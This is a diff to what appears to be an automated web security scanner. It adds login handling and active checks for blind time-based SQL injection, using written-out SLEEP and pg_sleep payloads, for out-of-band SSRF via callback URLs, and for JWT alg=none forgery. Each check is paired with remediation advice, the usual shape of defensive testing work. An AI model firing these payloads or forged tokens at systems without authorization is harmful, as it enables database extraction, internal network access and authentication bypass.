@@ -28,30 +28,62 @@ class Identity:
     label: str
     login: str
     password: str
+    flow: str = "form"              # "form" | "json" | "bearer"
+    login_path: str = "/login"
+    bearer_token: Optional[str] = None   # for flow="bearer"
     cookies: Dict[str, str] = field(default_factory=dict)
+    headers: Dict[str, str] = field(default_factory=dict)
     authenticated: bool = False
+
+
+_COOKIE_ATTRS = {"path", "domain", "expires", "max-age", "samesite", "secure",
+                 "httponly", "priority", "partitioned"}
+
+
+def _capture_cookies(ident: Identity, set_cookie: str) -> None:
+    for m in re.finditer(r"(\w+)=([^;,\s]+)", set_cookie):
+        if m.group(1).lower() in _COOKIE_ATTRS:
+            continue
+        ident.cookies[m.group(1)] = m.group(2)
 
 
 async def establish_session(client: ScopedClient, base: str, ident: Identity,
                             login_path: Optional[str] = None) -> Exchange:
-    """Best-effort form login: GET the login page, POST credentials, capture the
-    session cookie. Returns the login exchange (evidence). Non-destructive."""
-    login_url = urljoin(base, login_path or "/login")
-    get_ex = await client.get(login_url)
-    # Heuristic field names cover most apps; a declared flow overrides in worker tier.
-    payload = {
-        "email": ident.login, "username": ident.login, "user": ident.login,
-        "login": ident.login, "password": ident.password, "pass": ident.password,
-    }
-    post_ex = await client.post(login_url, data=payload, cookies=ident.cookies)
-    sc = post_ex.response_headers.get("set-cookie", "")
-    _attrs = {"path", "domain", "expires", "max-age", "samesite", "secure",
-              "httponly", "priority", "partitioned"}
-    for m in re.finditer(r"(\w+)=([^;,\s]+)", sc):
-        if m.group(1).lower() in _attrs:
-            continue  # cookie attribute, not a cookie name=value pair
-        ident.cookies[m.group(1)] = m.group(2)
-    ident.authenticated = bool(ident.cookies) and post_ex.status < 400
+    """Declarative login (BUILD-PLAN §3.8): form, JSON, or bearer. Non-destructive.
+    Captures the resulting session cookie(s) / auth header for later requests."""
+    login_url = urljoin(base, login_path or ident.login_path or "/login")
+
+    if ident.flow == "bearer":
+        # Caller supplied a token directly (or use the password as the token).
+        token = ident.bearer_token or ident.password
+        ident.headers["Authorization"] = f"Bearer {token}"
+        probe = await client.get(base, headers=ident.headers)
+        ident.authenticated = probe.status < 400
+        return probe
+
+    await client.get(login_url)  # prime any CSRF/session scaffolding
+    if ident.flow == "json":
+        post_ex = await client.post(
+            login_url,
+            headers={"Content-Type": "application/json"},
+            json={"email": ident.login, "username": ident.login,
+                  "password": ident.password},
+            cookies=ident.cookies)
+        # JSON APIs often return a bearer token in the body; capture common shapes.
+        body = post_ex.body_snippet or ""
+        m = re.search(r'"(?:access_token|token|jwt|id_token)"\s*:\s*"([^"]+)"', body)
+        if m:
+            ident.headers["Authorization"] = f"Bearer {m.group(1)}"
+    else:  # form (default) — heuristic field names cover most apps
+        post_ex = await client.post(
+            login_url,
+            data={"email": ident.login, "username": ident.login, "user": ident.login,
+                  "login": ident.login, "password": ident.password, "pass": ident.password},
+            cookies=ident.cookies)
+
+    _capture_cookies(ident, post_ex.response_headers.get("set-cookie", ""))
+    ident.authenticated = (bool(ident.cookies) or "Authorization" in ident.headers) \
+        and post_ex.status < 400
     return post_ex
 
 
@@ -69,7 +101,7 @@ async def map_app(client: ScopedClient, base: str, ident: Identity,
             continue
         seen.add(url)
         try:
-            ex = await client.get(url, cookies=ident.cookies)
+            ex = await client.get(url, cookies=ident.cookies, headers=ident.headers)
         except Exception:
             continue
         exchanges.append(ex)
@@ -313,6 +345,132 @@ async def run_injection_reflection(client: ScopedClient, bb: Blackboard,
                     evidence=[ev], pheromone_base=0.85))
 
 
+_TIMING_PAYLOADS = ["1' AND SLEEP(5)-- -", "1) OR SLEEP(5)-- -", "';SELECT pg_sleep(5)-- -"]
+
+
+async def run_timing_injection(client: ScopedClient, bb: Blackboard,
+                               endpoints: List[str], ident: Identity) -> None:
+    """Live time-based (blind) injection via the timing oracle: measure a baseline,
+    then a sleep payload; a statistically large delay is external proof (I8)."""
+    import urllib.parse as u
+    for url in endpoints[:6]:
+        parsed = u.urlsplit(url)
+        qs = dict(u.parse_qsl(parsed.query))
+        if not qs:
+            continue
+        param = list(qs.keys())[0]
+        baseline = []
+        for _ in range(3):
+            try:
+                ex = await client.get(url, cookies=ident.cookies)
+                baseline.append(ex.elapsed_ms)
+            except Exception:
+                break
+        if len(baseline) < 2:
+            continue
+        probe_qs = dict(qs); probe_qs[param] = _TIMING_PAYLOADS[0]
+        probe = u.urlunsplit((parsed.scheme, parsed.netloc, parsed.path,
+                              u.urlencode(probe_qs), ""))
+        try:
+            pex = await client.get(probe, cookies=ident.cookies)
+        except Exception:
+            continue
+        res = oracles.timing(baseline_ms=baseline, probe_ms=pex.elapsed_ms)
+        if res.verdict == Verdict.VERIFIED:
+            ev = Evidence(id=new_id("EV"), kind="oracle-proof", summary=res.proof,
+                          data={"probe": probe, "param": param,
+                                "baseline_ms": baseline, "probe_ms": pex.elapsed_ms})
+            bb.write(Finding(
+                id=new_id(), title=f"Time-based (blind) SQL injection via '{param}'",
+                severity=Severity.HIGH, verdict=Verdict.VERIFIED, cwe="CWE-89",
+                owasp="A03:2021", wstg="WSTG-INPV-05", affected=probe,
+                summary="A time-delay payload measurably slowed the response, proving blind SQL injection.",
+                impact="Allows blind extraction of database contents and may enable full compromise.",
+                remediation="Use parameterized queries; never build SQL from user input.",
+                cvss_score=8.6, cvss_vector="CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:L/A:N",
+                evidence=[ev], pheromone_base=0.88))
+
+
+async def run_oob(client: ScopedClient, bb: Blackboard, endpoints: List[str],
+                  ident: Identity, collaborator) -> None:
+    """Live OOB oracle: inject a unique collaborator callback into likely SSRF
+    sinks; if the target calls back, that external interaction proves blind SSRF
+    (invariant I8). Skipped cleanly when no collaborator is configured."""
+    if not collaborator or not getattr(collaborator, "enabled", False):
+        return
+    import urllib.parse as u
+    ssrf_params = ["url", "uri", "callback", "webhook", "target", "dest", "image", "src", "feed"]
+    for url in endpoints[:8]:
+        parsed = u.urlsplit(url)
+        qs = dict(u.parse_qsl(parsed.query))
+        hit_param = next((p for p in ssrf_params if p in qs), None)
+        if not hit_param:
+            continue
+        callback = collaborator.register()
+        token = collaborator.token_of(callback)
+        probe_qs = dict(qs); probe_qs[hit_param] = callback
+        probe = u.urlunsplit((parsed.scheme, parsed.netloc, parsed.path,
+                              u.urlencode(probe_qs), ""))
+        try:
+            await client.get(probe, cookies=ident.cookies)
+        except Exception:
+            continue
+        interacted, ip = collaborator.poll(token)
+        res = oracles.oob_interaction(interacted=interacted, token=token, source_ip=ip)
+        if res.verdict == Verdict.VERIFIED:
+            ev = Evidence(id=new_id("EV"), kind="oracle-proof", summary=res.proof,
+                          data={"probe": probe, "param": hit_param, "callback": callback})
+            bb.write(Finding(
+                id=new_id(), title=f"Blind SSRF via '{hit_param}' (out-of-band confirmed)",
+                severity=Severity.HIGH, verdict=Verdict.VERIFIED, cwe="CWE-918",
+                owasp="A10:2021", wstg="WSTG-INPV-19", affected=probe,
+                summary="The server fetched an attacker-supplied URL, confirmed by an out-of-band callback.",
+                impact="Can reach internal services and cloud metadata, enabling credential theft and lateral movement.",
+                remediation="Allowlist outbound destinations; block link-local/metadata ranges; disable unused URL fetchers.",
+                cvss_score=8.6, cvss_vector="CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:L/A:N",
+                evidence=[ev], pheromone_base=0.9))
+
+
+async def run_jwt_checks(client: ScopedClient, bb: Blackboard, victim: Identity,
+                         endpoints: List[str]) -> None:
+    """Typed JWT adapter checks: detect a JWT, then actively test alg=none
+    acceptance against a protected endpoint (CWE-347, proven by 200 w/ forged)."""
+    from .tools import JwtAdapter
+    j = JwtAdapter()
+    token = next((v for v in victim.cookies.values() if j.looks_like_jwt(v)), None)
+    if not token:
+        return
+    decoded = j.decode(token)
+    if not decoded:
+        return
+    # A protected endpoint that returned 200 with the real session.
+    protected = next((u for u in endpoints if "/api/" in u), endpoints[0] if endpoints else None)
+    if not protected:
+        return
+    forged = j.forge_none(decoded)
+    cookie_name = next((k for k, v in victim.cookies.items() if v == token), "token")
+    try:
+        with_real = await client.get(protected, cookies=victim.cookies)
+        forged_cookies = dict(victim.cookies); forged_cookies[cookie_name] = forged
+        with_forged = await client.get(protected, cookies=forged_cookies)
+    except Exception:
+        return
+    if with_real.status == 200 and with_forged.status == 200 \
+            and with_forged.body_snippet == with_real.body_snippet:
+        ev = Evidence(id=new_id("EV"), kind="oracle-proof",
+                      summary="server accepted a forged alg=none JWT (signature stripped)",
+                      data={"endpoint": protected, "alg_original": decoded.header.get("alg")})
+        bb.write(Finding(
+            id=new_id(), title="JWT signature bypass — alg=none accepted",
+            severity=Severity.CRITICAL, verdict=Verdict.VERIFIED, cwe="CWE-347",
+            owasp="A02:2021", wstg="WSTG-SESS-10", affected=protected,
+            summary="The application accepts a JWT whose signature was stripped via alg=none, allowing arbitrary claim forgery.",
+            impact="An attacker can forge any identity or role, fully bypassing authentication and authorization.",
+            remediation="Reject alg=none and algorithm confusion; pin the expected algorithm and verify signatures with the correct key type.",
+            cvss_score=9.8, cvss_vector="CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+            evidence=[ev], pheromone_base=0.98))
+
+
 async def run_cors_check(client: ScopedClient, bb: Blackboard, base: str,
                          ident: Identity) -> None:
     """Reflected-Origin CORS misconfiguration: send a foreign Origin and see if the
@@ -348,8 +506,8 @@ async def run_access_control(client: ScopedClient, bb: Blackboard,
     for url in candidates:
         try:
             anon = await client.get(url)                       # no session (control)
-            v = await client.get(url, cookies=victim.cookies)
-            a = await client.get(url, cookies=attacker.cookies)
+            v = await client.get(url, cookies=victim.cookies, headers=victim.headers)
+            a = await client.get(url, cookies=attacker.cookies, headers=attacker.headers)
         except Exception:
             continue
         res = oracles.differential_access(as_anon=anon, as_victim=v, as_attacker=a)
